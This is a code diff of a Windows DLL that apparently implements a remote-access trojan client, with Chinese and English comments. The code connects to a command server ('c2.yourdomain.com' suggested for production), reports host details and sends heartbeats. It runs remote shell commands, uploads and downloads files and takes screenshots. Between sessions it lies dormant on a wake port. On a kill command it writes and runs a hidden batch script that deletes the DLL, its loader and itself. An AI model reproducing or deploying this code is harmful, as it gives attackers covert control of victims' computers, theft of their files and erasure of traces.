@@ -1,223 +1,283 @@
-﻿// dllmain.cpp : 定义 DLL 应用程序的入口点。
 #include "pch.h"
 #include "MyClient.h"
-#include "Command.h"
+#include "../Common/Command.h"
 #include "Utility.h"
-#include <iostream>
+#include <cstdio>
 
-#define IP "127.0.0.1"
-//#define IP "192.168.248.1"
-#define PORT 65533
-#define HEARTBEAT_TIME 10000
-#define ReconnectionTime 1000
-#define FILE_PATH_LEN 256
+// Server address: use domain name for production, IP for local testing.
+// In production, point this domain to your server via DNS A record.
+// Example: "c2.yourdomain.com" or "127.0.0.1" for local dev.
+#define SERVER_HOST    "127.0.0.1"
+#define PORT           65533
+#define WAKE_PORT      65534
+#define HEARTBEAT_TIME 30000
+#define RECONNECT_TIME 3000
 
-HANDLE hMutex = NULL;
-HMODULE g_hDll = NULL;
-HANDLE hSendHeartBeat = NULL;
-HANDLE hRecvThread = NULL;
+static CRITICAL_SECTION critSec;
+static HANDLE hHBThread = NULL;
+static HMODULE g_hModule = NULL;  // DLL module handle for self-delete
 
+// Self-destruct: create a bat script that waits for process exit,
+// then deletes DLL, Loader exe, and itself.
+static void SelfDestruct() {
+    // Get DLL path
+    wchar_t dllPath[MAX_PATH] = {};
+    GetModuleFileNameW(g_hModule, dllPath, MAX_PATH);
 
-DWORD WINAPI SendHeartBeat(LPVOID lpThreadParameter) {
-	MySocket* s = (MySocket*)lpThreadParameter;
-	// 创建新类发送心跳
-	MySocket* SendHB = s->New();
-	while (true) {
-		Sleep(HEARTBEAT_TIME);
-		if (!SendHB->MySendHeartBeat()) {
-			SendHB->FreeCopy();
-			return 1;
-		}
-	}
-	return 0;
+    // Get Loader exe path
+    wchar_t exePath[MAX_PATH] = {};
+    GetModuleFileNameW(NULL, exePath, MAX_PATH);
+
+    // Build bat path in temp dir
+    wchar_t tempDir[MAX_PATH] = {};
+    GetTempPathW(MAX_PATH, tempDir);
+    wchar_t batPath[MAX_PATH] = {};
+    swprintf(batPath, MAX_PATH, L"%s_cleanup_%lu.bat", tempDir, GetCurrentProcessId());
+
+    // Write bat: wait for process to die, then delete everything
+    FILE* f = _wfopen(batPath, L"w");
+    if (f) {
+        fprintf(f, "@echo off\n");
+        fprintf(f, ":wait\n");
+        fprintf(f, "tasklist /FI \"PID eq %lu\" 2>nul | find \"%lu\" >nul\n",
+            GetCurrentProcessId(), GetCurrentProcessId());
+        fprintf(f, "if not errorlevel 1 (\n");
+        fprintf(f, "    timeout /t 1 /nobreak >nul\n");
+        fprintf(f, "    goto wait\n");
+        fprintf(f, ")\n");
+        fwprintf(f, L"del /f /q \"%s\"\n", dllPath);
+        fwprintf(f, L"del /f /q \"%s\"\n", exePath);
+        // Delete bat itself
+        fwprintf(f, L"del /f /q \"%s\"\n", batPath);
+        fclose(f);
+
+        // Launch bat hidden
+        STARTUPINFOW si = { sizeof(si) };
+        si.dwFlags = STARTF_USESHOWWINDOW;
+        si.wShowWindow = SW_HIDE;
+        PROCESS_INFORMATION pi = {};
+        wchar_t cmdLine[MAX_PATH + 32];
+        swprintf(cmdLine, MAX_PATH + 32, L"cmd.exe /c \"%s\"", batPath);
+        CreateProcessW(NULL, cmdLine, NULL, NULL, FALSE,
+            CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
+
+    // Terminate self
+    TerminateProcess(GetCurrentProcess(), 0);
 }
 
-DWORD WINAPI RecvPacket(LPVOID lpThreadParameter) {
-	MySocket* s = (MySocket*)lpThreadParameter;
-
-	while (!s->Connect(IP, PORT)) { // 连接失败则1秒后重新连接
-		wprintf(L"Connect Error %d\n", WSAGetLastError());
-		Sleep(ReconnectionTime);
-	}
-	// 向服务端发送连接成功
-	//char buf[20] = "Connect Success";
-
-	//send(s->GetSock(), buf, 20, 0);
-
-	// 如果已经创建过心跳功能线程，则释放，重新创建
-	if (hSendHeartBeat != NULL) {
-		CloseHandle(hSendHeartBeat);
-	}
-
-	// 获取并发送该PC的信息
-	PCMsg* msg = s->GetPCMsg();
-
-	if (!s->SendMsg(msg)) {
-		printf("SendMsg Error %d\n", WSAGetLastError());
-		return 1;
-	}
-
-	//// 创建心跳线程
-	//hSendHeartBeat = CreateThread(
-	//	NULL, 0, (LPTHREAD_START_ROUTINE)SendHeartBeat, (LPVOID)s, 0, NULL
-	//);
-
-	//if (hSendHeartBeat == NULL) {
-	//	wprintf(L"Create thread error %d\n", GetLastError());
-	//	return 1;
-	//}
-
-	// 主线程：接收指令
-	UINT32 command = 0;
-	wchar_t* cmd = new wchar_t[CMDSIZE];
-	wchar_t* sendbuf = new wchar_t[CMDSIZE];
-	char* Bytebuf = new char[CMDSIZE];
-	char* FileBuf = NULL;
-	while (true) {
-		if (!s->RecvIns(&command)) {
-			wprintf(L"Recv Ins error %d\n", WSAGetLastError());
-			return 1;
-		}
-
-		switch (command) {
-		case HELP: {
-			break;
-		}
-		case CMD: {
-			memset(cmd, 0, CMDSIZE);
-			wprintf(L"Wait For Recv Command\n");
-			if (!s->RecvCommand(cmd, Bytebuf)) {
-				wprintf(L"Recv Command Error %d\n", WSAGetLastError());
-				break;
-			}
-			wprintf(L"%s\n", cmd);
-			// 接收成功就开始执行
-			PipeCmd(cmd, sendbuf, 1);
-			// 发送sendbuf
-			if (!s->SendResult(sendbuf, Bytebuf)) {
-				wprintf(L"Send Cmd Res Error %d\n", WSAGetLastError());
-				break;
-			}
-			break;
-		}
-		case UPLOAD: {
-			UINT32 FileLen = 0;
-			wchar_t* Path = new wchar_t[FILE_PATH_LEN];
-			ZeroMemory(Path, FILE_PATH_LEN * sizeof(wchar_t));
-
-			wprintf(L"Recv Server File Path\n");
-			// 先接收文件路径
-
-			if (!s->RecvCommand(Path, Bytebuf)) {
-				wprintf(L"Recv Server File Path error %d\n", WSAGetLastError());
-				break;
-			}
-
-			// 再new文件的空间
-			FileBuf = new char[FILEBUFFERLEN * sizeof(char)];
-			ZeroMemory(FileBuf, FILEBUFFERLEN * sizeof(char));
-
-			wprintf(L"Recv Server File\n");
-			// 接收文件
-			if (!s->RecvFile(FileBuf, FILEBUFFERLEN)) {
-				wprintf(L"Recv File error %d\n", WSAGetLastError());
-				return false;
-			}
-			// 写入文件
-			if (!s->WriteToFile(FileBuf, Path)) {
-				wprintf(L"Recv File Error %d\n", WSAGetLastError());
-				return false;
-			}
-
-			wprintf(L"Upload File Success\n");
-			delete[] FileBuf;
-			break;
-		}
-		case DOWNLOAD: {
-			UINT32 FileLen = 0;
-			wchar_t* Path = new wchar_t[FILE_PATH_LEN];
-			ZeroMemory(Path, FILE_PATH_LEN * sizeof(wchar_t));
-
-			// 先接收文件路径
-			if (!s->RecvCommand(Path, Bytebuf)) {
-				wprintf(L"Recv Server File Path error %d\n", WSAGetLastError());
-				break;
-			}
-
-			wprintf(L"Recv Server File Path\n");
-			// 打开文件并写入缓冲区
-			int ret = s->ReadFromFile(Path, &FileLen, &FileBuf);
-			// 发送ReadFromFile的返回值
-			if (!s->SendCommand(ret)) {
-				wprintf(L"Send Command Error %d\n", WSAGetLastError());
-				return false;
-			}
-
-			if (ret == 1) {
-				wprintf(L"Open File Error %d\n", GetLastError());
-				break;
-			}
-			else if (ret == 2){
-				wprintf(L"Read From File Error %d\n", GetLastError());
-				break;
-			}
-			// 发送文件到server
-			if (!s->SendFile(FileBuf, FileLen)) {
-				wprintf(L"Send File Error %d\n", WSAGetLastError());
-				return false;
-			}
-			wprintf(L"Send File To Server Success\n");
-			break;
-		}
-		case SCREENSHOT: {
-			break;
-		}
-		case SUICIDE: {
-			s->Free();
-			//WaitForSingleObject(hSendHeartBeat, INFINITE);
-			CloseHandle(hSendHeartBeat);
-			delete[] Bytebuf;
-			delete[] sendbuf;
-			delete[] cmd;
-			goto exit;
-
-		}
-		}
-	}
-
-exit:
-	//ExitThread(0);
-	//FreeLibraryAndExitThread(g_hDll, 0);
-	return 0;
+static DWORD WINAPI HeartBeatThread(LPVOID p) {
+    MySocket* s = ((MySocket*)p)->New();
+    while (true) {
+        if (!s->SendHeartBeat()) { s->FreeCopy(); delete s; return 1; }
+        Sleep(HEARTBEAT_TIME);
+    }
 }
 
-BOOL APIENTRY DllMain(HMODULE hModule,
-	DWORD  ul_reason_for_call,
-	LPVOID lpReserved
-) {
-	switch (ul_reason_for_call) {
-	case DLL_PROCESS_ATTACH: {
-		hMutex = CreateMutex(NULL, NULL, NULL);
-		g_hDll = hModule;
-		MySocket* myClient = NULL;
-		myClient = new MySocket;
+// Block until server sends a wake signal to WAKE_PORT.
+// Returns true if woken successfully, false on error.
+static bool WaitForWake() {
+    WSADATA wsa;
+    WSAStartup(MAKEWORD(2, 2), &wsa);
 
-		if (!myClient->SocketInit(hMutex)) {
-			return false;
-		}
-		hRecvThread = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)RecvPacket, (LPVOID)myClient, 0, NULL);
+    SOCKET listenSock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    if (listenSock == INVALID_SOCKET) return false;
 
-		break;
-	}
-	case DLL_THREAD_ATTACH:
-	case DLL_THREAD_DETACH:
-	case DLL_PROCESS_DETACH:
-		//delete myCilent;
-		//CloseHandle(hMutex);
-		//WaitForSingleObject(hRecvThread, INFINITE);
-		//FreeLibraryAndExitThread(g_hDll, 0);
-		break;
-	}
-	return TRUE;
+    int opt = 1;
+    setsockopt(listenSock, SOL_SOCKET, SO_REUSEADDR, (const char*)&opt, sizeof(opt));
+
+    sockaddr_in addr = {};
+    addr.sin_family = AF_INET;
+    addr.sin_port = htons(WAKE_PORT);
+    addr.sin_addr.S_un.S_addr = INADDR_ANY;
+
+    if (bind(listenSock, (sockaddr*)&addr, sizeof(addr)) == SOCKET_ERROR) {
+        closesocket(listenSock);
+        return false;
+    }
+    if (listen(listenSock, 1) == SOCKET_ERROR) {
+        closesocket(listenSock);
+        return false;
+    }
+
+    // Block here: client is dormant, waiting for server to connect
+    SOCKET conn = accept(listenSock, NULL, NULL);
+    closesocket(listenSock);
+    if (conn == INVALID_SOCKET) return false;
+
+    // Receive wake magic
+    UINT32 netMagic = 0;
+    int ret = recv(conn, (char*)&netMagic, 4, 0);
+    closesocket(conn);
+
+    return (ret == 4 && ntohl(netMagic) == PACKET_MAGIC);
 }
 
+static DWORD WINAPI MainThread(LPVOID p) {
+    MySocket* s = (MySocket*)p;
+    bool firstRun = true;
+
+    while (true) {
+        // --- 阶段 1: 首次直接连接；之后进入假死，等 server 唤醒 ---
+        if (firstRun) {
+            firstRun = false;
+        } else {
+            // 假死状态：监听 WAKE_PORT，阻塞等待 server 唤醒信号
+            if (!WaitForWake()) {
+                Sleep(RECONNECT_TIME);
+                continue;
+            }
+            // 被唤醒，重新初始化 socket
+            if (!s->SocketInit(critSec)) return 1;
+        }
+
+        // --- 阶段 2: 连接 server ---
+        while (!s->Connect(SERVER_HOST, PORT)) Sleep(RECONNECT_TIME);
+
+        // --- 阶段 3: 握手，发送本机信息 ---
+        PCMsg* msg = s->GetPCMsg();
+        if (!msg || !s->SendMsg(msg)) {
+            delete msg;
+            s->Free();
+            if (!s->SocketInit(critSec)) return 1;
+            Sleep(RECONNECT_TIME);
+            continue;
+        }
+        delete msg;
+
+        // --- 阶段 4: 启动心跳线程 ---
+        hHBThread = CreateThread(NULL, 0, HeartBeatThread, s, 0, NULL);
+        if (!hHBThread) {
+            s->Free();
+            if (!s->SocketInit(critSec)) return 1;
+            Sleep(RECONNECT_TIME);
+            continue;
+        }
+        Sleep(500);
+
+        // --- 阶段 4: 命令循环（被控状态） ---
+        UINT32 cmd = 0;
+        bool session = true;
+        while (session) {
+            if (!s->RecvUint32(&cmd)) break;  // 网络断开 → 跳出
+
+            switch (cmd) {
+            case HELP: break;
+
+            case CMD: {
+                wchar_t* inst = nullptr;
+                if (!s->RecvString(&inst)) { session = false; break; }
+
+                wchar_t* result = new wchar_t[CMDSIZE];
+                ZeroMemory(result, CMDSIZE * sizeof(wchar_t));
+
+                if (!PipeCmd(inst, result, true)) {
+                    wchar_t errBuf[512];
+                    swprintf(errBuf, 512, L"Command execution failed: %s", inst);
+                    s->SendStatus(false, errBuf);
+                    delete[] inst; delete[] result;
+                    break;
+                }
+
+                s->SendStatus(true);
+                s->SendString(result);
+                delete[] inst; delete[] result;
+                break;
+            }
+
+            case UPLOAD: {
+                wchar_t* path = nullptr;
+                if (!s->RecvString(&path)) { session = false; break; }
+
+                wchar_t err[512] = {};
+                if (s->RecvFileToDisk(path, err, 512)) {
+                    s->SendStatus(true);
+                }
+                else {
+                    wchar_t emsg[1024];
+                    swprintf(emsg, 1024, L"Upload write failed for '%s': %s", path, err);
+                    s->SendStatus(false, emsg);
+                }
+                delete[] path;
+                break;
+            }
+
+            case DOWNLOAD: {
+                wchar_t* path = nullptr;
+                if (!s->RecvString(&path)) { session = false; break; }
+
+                {
+                    HANDLE hFile = CreateFileW(path, GENERIC_READ, FILE_SHARE_READ, NULL,
+                        OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL | FILE_FLAG_SEQUENTIAL_SCAN, NULL);
+                    if (hFile == INVALID_HANDLE_VALUE) {
+                        wchar_t emsg[512];
+                        swprintf(emsg, 512, L"File not found or access denied (error=%lu): %s", GetLastError(), path);
+                        s->SendStatus(false, emsg);
+                        delete[] path; break;
+                    }
+                    DWORD fileSize = GetFileSize(hFile, NULL);
+                    if (fileSize == INVALID_FILE_SIZE || fileSize > MAX_PACKET_SIZE) {
+                        wchar_t emsg[512];
+                        swprintf(emsg, 512, L"File too large (size=%lu): %s", fileSize, path);
+                        CloseHandle(hFile);
+                        s->SendStatus(false, emsg);
+                        delete[] path; break;
+                    }
+                    char* buf = new char[fileSize];
+                    DWORD bytesRead;
+                    if (!ReadFile(hFile, buf, fileSize, &bytesRead, NULL)) {
+                        wchar_t emsg[512];
+                        swprintf(emsg, 512, L"ReadFile failed (error=%lu): %s", GetLastError(), path);
+                        CloseHandle(hFile); delete[] buf;
+                        s->SendStatus(false, emsg);
+                        delete[] path; break;
+                    }
+                    CloseHandle(hFile);
+
+                    s->SendStatus(true);
+                    s->SendPacket(buf, bytesRead);
+                    delete[] buf;
+                }
+                delete[] path;
+                break;
+            }
+
+            case SCREENSHOT: {
+                s->CaptureAndSendScreenshot();
+                break;
+            }
+
+            case SUICIDE:
+                session = false;
+                break;
+
+            case KILL:
+                // Clean up before self-destruct
+                if (hHBThread) { TerminateThread(hHBThread, 0); CloseHandle(hHBThread); hHBThread = NULL; }
+                s->Free();
+                SelfDestruct();  // does not return
+                break;
+            }
+        }
+
+        // --- 阶段 6: 断连清理，进入假死状态 ---
+        if (hHBThread) { TerminateThread(hHBThread, 0); CloseHandle(hHBThread); hHBThread = NULL; }
+        s->Free();
+        // 回到 while(true) 顶部 → WaitForWake() 阻塞等待 server 唤醒
+    }
+
+    return 0;
+}
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        g_hModule = hModule;
+        InitializeCriticalSection(&critSec);
+        MySocket* c = new MySocket;
+        if (!c->SocketInit(critSec)) { delete c; return FALSE; }
+        CreateThread(NULL, 0, MainThread, c, 0, NULL);
+    }
+    return TRUE;
+}
